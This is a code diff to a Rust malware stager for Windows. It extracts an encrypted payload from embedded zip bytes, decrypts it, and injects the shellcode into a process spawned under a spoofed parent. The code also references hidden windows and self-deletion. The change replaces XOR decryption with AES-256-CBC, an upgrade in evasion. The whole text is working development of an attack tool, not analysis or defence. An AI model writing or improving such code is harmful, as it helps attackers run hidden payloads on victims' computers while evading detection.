@@ -3,7 +3,11 @@ mod injection;
 mod ppid_spoof;
 mod utils;
 
+use aes::Aes256;
+use cbc::cipher::{block_padding::Pkcs7, BlockDecryptMut, KeyIvInit};
 use std::os::windows::process::CommandExt;
+
+type Aes256CbcDec = cbc::Decryptor<Aes256>;
 const CREATE_NO_WINDOW: u32 = 0x0800_0000;
 
 fn self_delete() {
@@ -54,8 +58,14 @@ fn main() {
 
     let len = u32::from_le_bytes(zip_bytes[pos+8..pos+12].try_into().unwrap_or([0;4])) as usize;
     let encrypted = &zip_bytes[pos+12..pos+12+len];
-    let key = unsafe { config::STAGER_CONFIG.key() };
-    let shellcode: Vec<u8> = encrypted.iter().enumerate().map(|(i, b)| b ^ key[i % key.len()]).collect();
+    let (key, iv) = unsafe { (config::STAGER_CONFIG.key(), config::STAGER_CONFIG.iv()) };
+    let mut dec_buf = encrypted.to_vec();
+    let shellcode = match Aes256CbcDec::new(key.into(), iv.into())
+        .decrypt_padded_mut::<Pkcs7>(&mut dec_buf)
+    {
+        Ok(sc)  => sc.to_vec(),
+        Err(_)  => return,
+    };
 
     // Stage 3: Spawn sacrificial process with spoofed parent, inject shellcode
     if let Err(e) = injection::inject(parent_pid, &shellcode) {
